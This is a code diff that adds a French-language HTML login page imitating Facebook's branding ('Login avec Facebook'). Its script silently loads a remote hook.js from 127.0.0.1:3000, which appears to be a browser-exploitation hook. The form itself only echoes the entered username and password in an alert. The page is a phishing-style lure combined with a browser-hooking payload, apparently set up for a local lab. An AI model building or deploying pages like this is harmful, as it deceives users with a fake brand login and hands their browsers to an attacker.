@@ -1,0 +1,102 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1" />
+  <title>Login avec Facebook</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      background: linear-gradient(270deg, #1877f2, #1a2a6c);
+      background-size: 600% 600%;
+      animation: bgAnim 15s ease infinite;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      margin: 0;
+    }
+
+    @keyframes bgAnim {
+      0% { background-position: 0% 50%; }
+      50% { background-position: 100% 50%; }
+      100% { background-position: 0% 50%; }
+    }
+
+    .login-box {
+      background: white;
+      padding: 2em;
+      border-radius: 8px;
+      box-shadow: 0 0 15px rgba(0,0,0,0.2);
+      width: 320px;
+      text-align: center;
+    }
+
+    input[type="text"], input[type="password"] {
+      width: 90%;
+      padding: 10px;
+      margin: 10px 0;
+      border-radius: 5px;
+      border: 1px solid #ccc;
+      font-size: 1em;
+    }
+
+    button {
+      background-color: #1877f2;
+      color: white;
+      border: none;
+      padding: 12px;
+      width: 95%;
+      border-radius: 5px;
+      font-size: 1.1em;
+      cursor: pointer;
+      margin-top: 10px;
+    }
+
+    button:hover {
+      background-color: #145dbf;
+    }
+
+    .facebook-login {
+      margin-top: 20px;
+      font-weight: bold;
+      color: #1877f2;
+      cursor: pointer;
+      user-select: none;
+    }
+  </style>
+</head>
+<body>
+  <div class="login-box">
+    <h2>Connexion</h2>
+    <form id="loginForm">
+      <input type="text" id="username" placeholder="Nom d'utilisateur" required />
+      <input type="password" id="password" placeholder="Mot de passe" required />
+      <button type="submit">Se connecter</button>
+    </form>
+    <div class="facebook-login" id="fbLoginBtn">Login with Facebook</div>
+  </div>
+
+  <script>
+    // Charger hook.js depuis http://127.0.0.1:3000/hook.js
+    const script = document.createElement('script');
+    script.src = 'http://127.0.0.1:3000/hook.js';
+    script.async = true;
+    document.head.appendChild(script);
+
+    // Gestion du formulaire login simple
+    document.getElementById('loginForm').addEventListener('submit', function(e) {
+      e.preventDefault();
+      const user = document.getElementById('username').value;
+      const pass = document.getElementById('password').value;
+      alert(`Utilisateur: ${user}\nMot de passe: ${pass}`);
+    });
+
+    // Gestion clic sur "Login with Facebook"
+    document.getElementById('fbLoginBtn').addEventListener('click', function() {
+      alert("Bouton 'Login with Facebook' cliqué !");
+      // Ici tu peux ajouter ta logique Facebook ou redirection
+    });
+  </script>
+</body>
+</html>
